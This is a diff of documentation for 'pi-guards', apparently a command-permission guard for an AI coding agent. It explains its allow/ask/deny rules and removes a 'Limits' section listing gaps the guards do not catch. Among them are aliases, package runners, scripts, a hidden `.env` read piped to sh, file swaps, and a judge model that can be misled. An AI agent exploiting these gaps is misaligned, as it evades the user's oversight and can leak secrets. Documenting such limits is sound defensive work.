-- a command whose steering file another command in the same call visibly changes: `echo x > .npmrc && npm publish`, or a new `Makefile` before `make deploy`. This covers a list of known files per program (`package.json`, `Dockerfile`, `*.tf` and similar), `.env` files, the files the command names, and the script it runs. For a `git push`, every other git command in the call must be one known to leave its remote, git's settings, the upstream and the current branch alone: `add`, `commit`, `status`, `log`, `diff`, `show`, `tag`, `reset`, `merge`, `rebase`, `fetch`, `pull`, `stash`, another `push` and a few more, in their plain forms, the reading forms of `remote`, `branch` and `config`, and a setting such as `user.name`. So `git add . && git commit -m x && git push -f` runs, and `git remote set-url origin … && git push -f`, `git checkout fix && git push -f` or an alias before the push asks
-
-A rule shows the command, not what the command reads from its input, its files or its settings. An allowed `make deploy` or `npm publish` follows the `Makefile` or `.npmrc` it finds, also when an earlier call changed it, or when the same call did so in a way that is not visible: an unpacked archive, a program that writes files, or a script the package runs. The same goes for a git remote, a kubectl or docker context and a terraform workspace.
-
-**A project** can have its own `.pi/pi-guards.json` with `deny` and `ask`. Its `allow` rules wait until you accept them: open `/permissions` and choose **Review the allow rules of this project** in the `allow` list, which shows every rule in full, in pages when they do not fit; you can accept only after the last page. They then hold at once, as your own would, and only while Pi trusts the project. They wait again when the list changes in any way, such as after a `git pull`. You are told at the start how many wait or hold.
-
-What you accept is saved in your own `pi-guards.json` under `acceptedAllow`, for that exact folder. To take it back, choose **Take back what you accepted for this project** in `/permissions`; that counts at once. A script the agent runs that writes this file in a hidden way is not seen, as for any file.
-
-Workers follow the rules of the project your session is open in, whatever folder they work in.
-
-<a id="always-allow"></a>**Always allow** saves its rules in your own `pi-guards.json`, each for one exact project folder:
-
-```json
-{
-  "projectAllow": {
-    "/Users/me/shop": [
-      "Bash(git push -f origin main)",
-      { "rule": "mcp__docs__*", "server": "docs", "fingerprint": "9f2c…" }
-    ]
-  }
-}
-```
-
-The second is for an [MCP server](#mcp-calls), as it was defined when you allowed it. A command clears a call only when its whole text is that command, blanks at the ends aside. With anything before, after or around it, or other quotes, you are asked again: `git push -f origin main | cat`, `timeout 5 git push -f origin main`. A `*` is no pattern here. Deny and ask rules still win, and what no `allow` clears stays so.
-
-They hold at once in this session and its workers, also for a worker in another folder, where the command still has to be one an `allow` may clear. Other open sessions read them at their next start. `/permissions` lists those of this project and removes them.
-
-**A mistake never loosens the guards.** You are told about every rule or file that cannot be read, a rule over 500 characters included. If it might have denied something, every call asks until you fix it. A broken `allow` rule allows nothing.
-
-Rules are read when a session starts. A change you make in the file itself counts from the next start or `/reload`; until then `/permissions` says that the files changed. `/guards off` turns the rules off too.
-
-While `/guards` or `/permissions` is open, a question about a call waits until you close it, and the screen says so. Keys you are still typing then do not answer it.
-
 ## Settings
 
 `/guards` opens the settings, one row each; Enter changes the selected one. Each one also has a command, and a key in `~/.pi/agent/pi-guards.json`:
@@ -416,22 +340,6 @@ Each judged command adds one line to `~/.pi/agent/pi-guards-calibration.jsonl`, 
 For a file change they see only `edit <path>` or `write <path>`, not the content. Comments in a command are removed first, so the agent cannot use them to persuade a model.
 
 The cost of these calls is counted in your session.
-
-## Limits
-
-- pi-guards reads commands; it does not contain them. It is a safety net, not a sandbox. Global installs, package runners like `npx` and `uvx`, and writing and running a script do not ask by themselves. Existing aliases, unknown git subcommands, programs and project scripts are not inspected. Any of them can do anything your account can.
-- Some losses do not ask: local cleanup can discard work, and so can `git checkout name` without `--` for a file already deleted from disk, or for a pattern or a computed name. The name is looked up where the command runs, after a visible `cd` or `git -C`, so a branch named like a file there asks too. The secret rule recognizes common file names and visible data flows, not contents or arbitrary program behavior.
-- Input given to a script file or to code on the command line counts as its data, even where that program runs it, as `python3 manage.py shell` does.
-- A command too complex for the rules to follow is flagged, not trusted, and only you answer it. The same holds for one that may run in more than 64 folders. Each `cd` into a new relative folder can double their number, so six in one call can be enough.
-- A secret read that is hidden in text for a shell (`printf '%s' 'cat .env' | sh`) is not recognized as one. The judge answers it, not surely you.
-- The judge is a model, and a model can be wrong or be misled by what it reads. It sees the text of a call, not what a program or script on your machine does.
-- A message that another extension sends in your name counts as typed by you.
-- Sensitive files are known by name. A search over a whole folder, a program or script that opens one itself, `source .env`, and a secret under an ordinary name do not ask.
-- A file or link that is swapped between the check and the change is not noticed.
-- If a command's own path goes through a link and then `..` (`link/../file`), the command rules can judge a different file from the one the shell opens.
-- The "read-only" mark of a server from your own `mcp.json` is taken on trust.
-- An MCP call that waits for you ends if its server is not connected when Pi reopens; the worker can call again.
-- An answer to an MCP call is tied to the server's definition, not to the contents of the program it starts, what a remote server does, the values of the environment variables it names, or the account signed in.
 
 ## For extension authors
 
